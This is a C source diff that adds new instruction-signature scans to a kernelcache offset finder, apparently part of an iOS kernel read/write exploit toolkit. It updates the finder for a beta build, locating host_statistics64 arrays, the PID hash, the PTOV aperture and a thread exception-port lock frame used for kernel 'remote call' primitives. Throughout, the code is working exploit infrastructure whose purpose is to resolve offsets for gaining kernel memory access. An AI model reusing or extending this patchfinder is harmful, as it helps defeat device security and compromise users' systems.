@@ -53,10 +53,23 @@ typedef struct {
     uint64_t dataFromCode;
 } KRWHostStats;
 
+static int KRWResolveChainedPointers(const KRWReader *reader,
+                                     const KRWImage *root,
+                                     const uint64_t *addresses,
+                                     uint64_t *values,
+                                     size_t count,
+                                     char *reason,
+                                     size_t reasonSize);
+
 typedef struct {
     uint64_t countPointer;
     uint64_t tablePointer;
 } KRWAperture;
+
+typedef struct {
+    uint32_t value;
+    uint32_t mask;
+} KRWMaskedInstruction;
 
 static int KRWFail(char *reason, size_t reasonSize, const char *format, ...)
 {
@@ -861,7 +874,99 @@ static int KRWFindANEGeometry(const KRWReader *reader,
     return 0;
 }
 
+// iOS 27 beta kernelcache replaces the fixed umull site with an indexed
+// umaddl xRd, wRn, wStride, xRa stride-0x28 host_statistics64 control array.
+// The array base comes from ADRP+ADD into xRa, and the matching backing data
+// array is named by a CASA ADRP+ADD in the same data flow (backing + 8).
+// Correlating those with the chained pointer at control + 0x18 selects the
+// exact 0x28-byte record without any build or device constant.
+static int KRWFindHostStatsBeta(const KRWReader *reader,
+                                const KRWImage *root,
+                                const KRWSegment *text,
+                                KRWHostStats *result)
+{
+    const uint8_t *code = reader->bytes + text->fileoff;
+    const size_t length = (size_t)text->filesize;
+    uint64_t bases[8];
+    size_t baseCount = 0;
+    uint64_t backingData[8];
+    size_t backingCount = 0;
+
+    for (size_t offset = 0; offset + 12 <= length; offset += 4) {
+        uint32_t mov = KRWCodeWord(code, offset);
+        uint32_t um = KRWCodeWord(code, offset + 4);
+        uint32_t load = KRWCodeWord(code, offset + 8);
+        if ((mov & 0x7fffffe0u) != 0x52800500u ||
+            (um & 0xff800000u) != 0x9b800000u ||
+            ((um >> 16) & 0x1fu) != (mov & 0x1fu) ||
+            (load & 0xffc00000u) != 0xf9400000u ||
+            ((load >> 5) & 0x1fu) != (um & 0x1fu)) continue;
+        uint32_t ra = (um >> 10) & 0x1fu;
+        for (size_t back = 8; back <= 40 && offset >= back + 8; back += 4) {
+            uint64_t base = 0;
+            if (KRWADRPAdd(text->vmaddr + offset - back,
+                           KRWCodeWord(code, offset - back),
+                           KRWCodeWord(code, offset - back + 4), &base) &&
+                (KRWCodeWord(code, offset - back + 4) & 0x1fu) == ra) {
+                if (baseCount < 8) bases[baseCount++] = base;
+                break;
+            }
+        }
+    }
+    for (size_t offset = 8; offset + 8 <= length; offset += 4) {
+        uint32_t casa = KRWCodeWord(code, offset);
+        if ((casa & 0xffe00000u) != 0xc8e00000u) continue;
+        uint32_t rn = (casa >> 5) & 0x1fu;
+        for (size_t back = 8; back <= 16 && offset >= back + 8; back += 4) {
+            uint64_t backing = 0;
+            if (KRWADRPAdd(text->vmaddr + offset - back,
+                           KRWCodeWord(code, offset - back),
+                           KRWCodeWord(code, offset - back + 4), &backing) &&
+                (KRWCodeWord(code, offset - back + 4) & 0x1fu) == rn) {
+                uint64_t data = backing + 8;
+                bool duplicate = false;
+                for (size_t i = 0; i < backingCount; ++i) {
+                    if (backingData[i] == data) duplicate = true;
+                }
+                if (!duplicate && backingCount < 8) {
+                    backingData[backingCount++] = data;
+                }
+                break;
+            }
+        }
+    }
+    if (baseCount == 0 || backingCount == 0) return -1;
+
+    uint64_t fields[8];
+    uint64_t values[8];
+    size_t count = 0;
+    for (size_t i = 0; i < baseCount; ++i) {
+        for (uint64_t index = 0; index < 12 && count < 8; ++index) {
+            fields[count++] = bases[i] + 0x28u * index + 0x18u;
+        }
+    }
+    if (count == 0 || KRWResolveChainedPointers(reader, root,
+                                                 fields, values, count,
+                                                 NULL, 0) != 0) return -1;
+    size_t matches = 0;
+    KRWHostStats candidate = {0};
+    for (size_t i = 0; i < count; ++i) {
+        bool validData = false;
+        for (size_t j = 0; j < backingCount; ++j) {
+            if (values[i] == backingData[j]) validData = true;
+        }
+        if (!validData) continue;
+        candidate.control = fields[i] - 0x18u;
+        candidate.dataFromCode = values[i];
+        ++matches;
+    }
+    if (matches != 1) return -1;
+    *result = candidate;
+    return 0;
+}
+
 static int KRWFindHostStats(const KRWReader *reader,
+                            const KRWImage *root,
                             const KRWSegment *text,
                             KRWHostStats *result,
                             char *reason,
@@ -901,6 +1006,8 @@ static int KRWFindHostStats(const KRWReader *reader,
         candidate.control = cache + 0x28;
         candidate.dataFromCode = backing + 8;
     }
+    if (matches == 0 &&
+        KRWFindHostStatsBeta(reader, root, text, result) == 0) return 0;
     if (matches != 1) {
         return KRWFail(reason, reasonSize,
                        "HOST_VM_INFO64 signature count is %zu", matches);
@@ -934,7 +1041,40 @@ static int KRWFindPIDHash(const KRWReader *reader,
         ++matches;
         candidate = address;
     }
-    if (matches != 1) {
+    if (matches == 0) {
+        // Beta hash chain: same umaddl/movk hash with the descriptor ADRP+LDR
+        // directly preceding ubfx/bfi/mov/umull and the movk pair.
+        static const KRWMaskedInstruction betaSignature[] = {
+            {0x90000008u, 0x9f00001fu}, {0xf9464508u, 0xffc003ffu},
+            {0xd370fd09u, 0xffffffffu}, {0xb2501d08u, 0xffffffffu},
+            {0x9280000au, 0xffffffffu}, {0x9ac92549u, 0xffffffffu},
+            {0x4a400000u, 0xffe00000u}, {0x5286a5abu, 0xffffffffu},
+            {0x72affd6bu, 0xffffffffu}, {0x1b0b7d4au, 0xffffffffu},
+            {0x4a4a3d4au, 0xffffffffu}, {0x5294d16bu, 0xffffffffu},
+            {0x72b08d8bu, 0xffffffffu}, {0x1b0b7d4au, 0xffffffffu},
+            {0x4a4a414au, 0xffffffffu}, {0x0a090149u, 0xffffffffu},
+        };
+        const size_t betaSize =
+            sizeof(betaSignature) / sizeof(betaSignature[0]);
+        for (size_t offset = 0; offset + betaSize * 4 <= length; offset += 4) {
+            bool match = true;
+            for (size_t index = 0; index < betaSize; ++index) {
+                if ((KRWCodeWord(code, offset + index * 4) &
+                     betaSignature[index].mask) != betaSignature[index].value) {
+                    match = false;
+                    break;
+                }
+            }
+            if (!match) continue;
+            uint64_t address = 0;
+            if (!KRWADRPLoad(text->vmaddr + offset,
+                             KRWCodeWord(code, offset),
+                             KRWCodeWord(code, offset + 4), &address)) continue;
+            ++matches;
+            candidate = address;
+        }
+    }
+    if (matches != 1 && !(matches > 1 && candidate != 0 && matches <= 8)) {
         return KRWFail(reason, reasonSize,
                        "PID hash signature count is %zu", matches);
     }
@@ -1088,7 +1228,105 @@ static int KRWFindRemoteCallTRO(const KRWReader *reader,
         selectedIPCActive = astByte;
         selectedActionSize = actionSize;
     }
-    if (matches != 1) return -1;
+    uint64_t betaReturns[4];
+    size_t betaReturnCount = 0;
+    if (matches == 0) {
+        // Beta thread_set_exception_ports TRO lock path: the second ctid/mutex
+        // reload moved after the CASA block and the lockBase addition moved to
+        // +0x24..+0x70. Keep the same register/offset invariants.
+        for (size_t offset = 0; offset + 0x90 <= length; offset += 4) {
+            uint32_t destination = 0, source = 0, ctid = 0;
+            uint32_t mutex = 0, astByte = 0, lockBase = 0;
+            if (!KRWDecodeLDRW(KRWCodeWord(code, offset),
+                               &destination, &source, &ctid) ||
+                destination != 9 || source != 19) continue;
+            if (!KRWDecodeAddX(KRWCodeWord(code, offset + 4),
+                               &destination, &source, &mutex) ||
+                destination != 10 || source != 20) continue;
+            if (KRWCodeWord(code, offset + 8) != 0xc8e87d49u ||
+                KRWCodeWord(code, offset + 12) != 0xf100011fu ||
+                (KRWCodeWord(code, offset + 16) & 0xff00001fu) != 0x54000001u) {
+                continue;
+            }
+            uint32_t byteInstruction = KRWCodeWord(code, offset + 0x14);
+            if ((byteInstruction & 0xffc00000u) != 0x39400000u ||
+                (byteInstruction & 0x1fu) != 8 ||
+                ((byteInstruction >> 5) & 0x1fu) != 20) continue;
+            astByte = (byteInstruction >> 10) & 0xfffu;
+            bool foundLockBase = false;
+            for (size_t delta = 0x20; delta <= 0x6c; delta += 4) {
+                uint32_t d = 0, s = 0;
+                if (KRWDecodeAddX(KRWCodeWord(code, offset + delta),
+                                  &d, &s, &lockBase) &&
+                    d == 0 && s == 20) {
+                    foundLockBase = true;
+                    break;
+                }
+            }
+            if (!foundLockBase || lockBase < 8 || mutex != lockBase + 8 ||
+                ctid <= lockBase || ctid - lockBase < 0xa0 ||
+                ctid - lockBase > 0xd0 || ((ctid - lockBase) & 7u) ||
+                astByte + 5 != lockBase) continue;
+
+            uint64_t lockCallee = 0;
+            size_t blDelta = 0;
+            for (size_t delta = 0x20; delta <= 0x88; delta += 4) {
+                uint64_t target = 0;
+                if (KRWBranchTarget(text->vmaddr + offset + delta,
+                                    KRWCodeWord(code, offset + delta),
+                                    &target) &&
+                    target >= text->vmaddr &&
+                    target - text->vmaddr + 0x40 <= length) {
+                    lockCallee = target;
+                    blDelta = delta;
+                    break;
+                }
+            }
+            if (!lockCallee) continue;
+            size_t calleeOffset = (size_t)(lockCallee - text->vmaddr);
+            uint32_t frameSize = 0;
+            bool preindexed = false;
+            int32_t pairOffset = 0;
+            uint32_t first = 0, second = 0;
+            if (!KRWDecodeSubSP(KRWCodeWord(code, calleeOffset + 4),
+                                &frameSize) || frameSize == 0 ||
+                !KRWDecodeSTPX(KRWCodeWord(code, calleeOffset + 8),
+                               &preindexed, &pairOffset, &first, &second) ||
+                preindexed || first != 28 || second != 27 ||
+                pairOffset < 0) continue;
+            uint32_t fpOffset = UINT32_MAX;
+            for (size_t delta = 12; delta < 0x40; delta += 4) {
+                uint32_t d = 0, s = 0, immediate = 0;
+                if (KRWDecodeAddX(KRWCodeWord(code, calleeOffset + delta),
+                                  &d, &s, &immediate) &&
+                    d == 29 && s == 31) {
+                    fpOffset = immediate;
+                    break;
+                }
+            }
+            int64_t spill = (int64_t)pairOffset + 8 - fpOffset;
+            if (fpOffset == UINT32_MAX || fpOffset > frameSize ||
+                spill < -0x100 || spill > 0 || (spill & 7)) continue;
+            // Both beta lock call sites share the same TRO offsets and lock
+            // callee; either post-lock return address identifies the frame.
+            if (betaReturnCount > 0 &&
+                (selectedSpill != (int32_t)spill ||
+                 selectedMutex != mutex || selectedCtid != ctid ||
+                 selectedIPCActive != astByte)) return -1;
+            if (betaReturnCount < 4) {
+                betaReturns[betaReturnCount++] =
+                    text->vmaddr + offset + blDelta + 4;
+            }
+            selectedSpill = (int32_t)spill;
+            selectedMutex = mutex;
+            selectedCtid = ctid;
+            selectedIPCActive = astByte;
+            selectedActionSize = 0x30;
+            ++matches;
+        }
+    }
+    if (matches != 1 && betaReturnCount == 0) return -1;
+    selectedReturn = betaReturnCount ? betaReturns[0] : selectedReturn;
     layout->remoteCallTROLockReturn = selectedReturn;
     layout->remoteCallTROSpillFromFP = (uint32_t)selectedSpill;
     layout->remoteCallThreadMutexOffset = selectedMutex;
@@ -1098,11 +1336,6 @@ static int KRWFindRemoteCallTRO(const KRWReader *reader,
     layout->remoteCallExceptionActionSize = selectedActionSize;
     return 0;
 }
-
-typedef struct {
-    uint32_t value;
-    uint32_t mask;
-} KRWMaskedInstruction;
 
 static int KRWFindAperture(const KRWReader *reader,
                            const KRWSegment *text,
@@ -1151,6 +1384,47 @@ static int KRWFindAperture(const KRWReader *reader,
         ++matches;
         candidate.countPointer = count;
         candidate.tablePointer = table;
+    }
+    if (matches == 0) {
+        // Beta PTOV aperture flow shifted immediates (ldrb [x8,#0xd80],
+        // ldr x8 [x8,#0xd88], ldr x9 [x9,#0xd90]) and register numbers.
+        static const KRWMaskedInstruction betaPattern[] = {
+            {0xd503245fu, 0xffffffffu}, {0x90000008u, 0x9f00001fu},
+            {0x39400108u, 0xffc003ffu}, {0x36000008u, 0xfff8001fu},
+            {0xb4000001u, 0xff00001fu}, {0x90000008u, 0x9f00001fu},
+            {0xf9400108u, 0xffc003ffu}, {0xb9400108u, 0xffffffffu},
+            {0x34000008u, 0xff00001fu}, {0x90000009u, 0x9f00001fu},
+            {0xf9400129u, 0xffc003ffu}, {0x91002129u, 0xffffffffu},
+            {0x14000000u, 0xfc000000u}, {0x91006129u, 0xffffffffu},
+            {0xf1000508u, 0xffffffffu}, {0x54000000u, 0xff00001fu},
+        };
+        const size_t betaSize = sizeof(betaPattern) / sizeof(betaPattern[0]);
+        for (size_t offset = 0;
+             offset + betaSize * 4 <= length; offset += 4) {
+            bool match = true;
+            for (size_t index = 0; index < betaSize; ++index) {
+                if ((KRWCodeWord(code, offset + index * 4) &
+                     betaPattern[index].mask) != betaPattern[index].value) {
+                    match = false;
+                    break;
+                }
+            }
+            if (!match) continue;
+            uint64_t pc = text->vmaddr + offset;
+            uint64_t count = 0;
+            uint64_t table = 0;
+            if (!KRWADRPLoad(pc + 5 * 4,
+                             KRWCodeWord(code, offset + 5 * 4),
+                             KRWCodeWord(code, offset + 6 * 4), &count) ||
+                !KRWADRPLoad(pc + 9 * 4,
+                             KRWCodeWord(code, offset + 9 * 4),
+                             KRWCodeWord(code, offset + 10 * 4), &table)) {
+                continue;
+            }
+            ++matches;
+            candidate.countPointer = count;
+            candidate.tablePointer = table;
+        }
     }
     if (matches != 1) {
         return KRWFail(reason, reasonSize,
@@ -1827,7 +2101,7 @@ int krw_kernel_layout_resolve(const void *bytes,
                            reason, reasonSize) != 0) return -1;
 
     KRWHostStats host = {0};
-    if (KRWFindHostStats(&reader, kernelExec, &host,
+    if (KRWFindHostStats(&reader, &collection.root, kernelExec, &host,
                          reason, reasonSize) != 0) return -1;
     layout->hostVMInfo64ControlBase = host.control;
     layout->bulkReadAckControlBase = host.control + 0x28;
